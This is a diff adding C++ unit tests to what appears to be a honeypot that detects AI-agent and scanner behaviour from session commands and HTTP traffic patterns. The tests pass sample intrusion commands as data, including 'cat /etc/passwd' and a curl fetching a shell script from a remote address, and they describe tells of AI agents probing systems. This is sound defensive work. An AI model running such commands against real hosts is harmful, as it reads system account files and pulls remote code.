@@ -351,4 +351,90 @@ TEST(HttpAgentCompatibility, TooFewRequestsIsNotALabel) {
     EXPECT_FALSE(arapuca::enrich::http_agent_compatibility(signals).compatible);
 }
 
+// Narration after the command, and markdown leaked into the shell, are the
+// same tell as a leading comment: the agent is talking to its transcript.
+TEST(AgentCompatibility, TrailingCommentAndMarkdownCountAsNarration) {
+    SessionSignals signals;
+    signals.note_command("ls -la /home  # checking who lives here", 1);
+    signals.note_command("**Checking the running services next**", 1);
+    signals.note_command("cat /etc/passwd # now the users", 1);
+    signals.note_command("ls # short", 1);
+    // A hash inside a quoted string or a URL fragment is not a comment.
+    signals.note_command("curl http://198.51.100.9/a.sh#fragment", 1);
+    signals.note_command("grep '#include' /usr/include/stdio.h", 1);
+    EXPECT_EQ(3U, signals.verbose_commands);
+}
+
+// A short metronome is not a deliberate pace: three near-identical gaps
+// used to earn the pace family because the CV gate needed five.
+TEST(AgentCompatibility, ShortMetronomeIsNotDeliberatePace) {
+    SessionSignals signals;
+    signals.command_count = 4;
+    signals.inter_command_gaps_ms = {3000, 3050, 2980};
+    signals.note_command("# checking what is running here now", 1);
+    signals.note_command("# and now the home directories too", 1);
+    signals.note_command("ls -la /home/somebody/very/long/path", 1);
+    signals.note_command("systemctl status nginx --no-pager", 1);
+    const auto result = classify_session(signals);
+    EXPECT_EQ(std::string::npos, result.agent_reason.find("deliberate pace"))
+        << result.agent_reason;
+}
+
+// The same enumeration spread over several connections from one address
+// accumulates: the signals say how many connections they span, and the
+// reason names it, because a shared address can merge strangers.
+TEST(HttpAgentCompatibility, EnumerationAcrossConnectionsAccumulates) {
+    arapuca::enrich::HttpSignals signals;
+    signals.requests = 7;
+    signals.connections = 4;
+    signals.distinct_user_agents = 3;
+    signals.distinct_paths = 6;
+    signals.tool_and_browser_user_agent = true;
+    signals.inter_request_gaps_ms = {2400, 3100, 2800, 3500, 2600, 3000};
+
+    const auto result = arapuca::enrich::http_agent_compatibility(signals);
+    EXPECT_TRUE(result.compatible) << result.reason;
+    EXPECT_NE(std::string::npos, result.reason.find("4 connections")) << result.reason;
+}
+
+// One request per connection, the curl/agent default: the aggregate still
+// accumulates paths, user agents and gaps across the connections.
+TEST(HttpAddressAggregates, AccumulatesAcrossConnections) {
+    arapuca::enrich::HttpAddressAggregates aggregates;
+    arapuca::enrich::HttpSignals signals;
+    for (int i = 0; i < 7; ++i) {
+        signals = aggregates.observe("203.0.113.9", 40000 + i, i % 3, i, i == 0, i == 1,
+                                     i * 3000);
+    }
+    EXPECT_EQ(7U, signals.requests);
+    EXPECT_EQ(7U, signals.connections);
+    EXPECT_EQ(3U, signals.distinct_user_agents);
+    EXPECT_EQ(7U, signals.distinct_paths);
+    EXPECT_TRUE(signals.tool_and_browser_user_agent);
+    EXPECT_EQ(6U, signals.inter_request_gaps_ms.size());
+}
+
+// An address idle past the window starts again: yesterday's scanner does
+// not merge with today's visitor at a reused address.
+TEST(HttpAddressAggregates, IdleAddressStartsAgain) {
+    arapuca::enrich::HttpAddressAggregates aggregates;
+    aggregates.observe("203.0.113.9", 40000, 1, 1, false, false, 0);
+    const auto signals =
+        aggregates.observe("203.0.113.9", 40001, 2, 2, false, false, 11 * 60 * 1000);
+    EXPECT_EQ(1U, signals.requests);
+    EXPECT_EQ(1U, signals.connections);
+}
+
+// At the cap the oldest aggregate goes, not an arbitrary one.
+TEST(HttpAddressAggregates, EvictsTheOldestAtTheCap) {
+    arapuca::enrich::HttpAddressAggregates aggregates(2);
+    aggregates.observe("198.51.100.1", 1, 1, 1, false, false, 0);
+    aggregates.observe("198.51.100.2", 1, 1, 1, false, false, 1000);
+    aggregates.observe("198.51.100.2", 1, 1, 1, false, false, 2000);
+    aggregates.observe("198.51.100.3", 1, 1, 1, false, false, 3000);
+    EXPECT_EQ(2U, aggregates.size());
+    const auto kept = aggregates.observe("198.51.100.2", 1, 1, 1, false, false, 4000);
+    EXPECT_EQ(3U, kept.requests);
+}
+
 }  // namespace
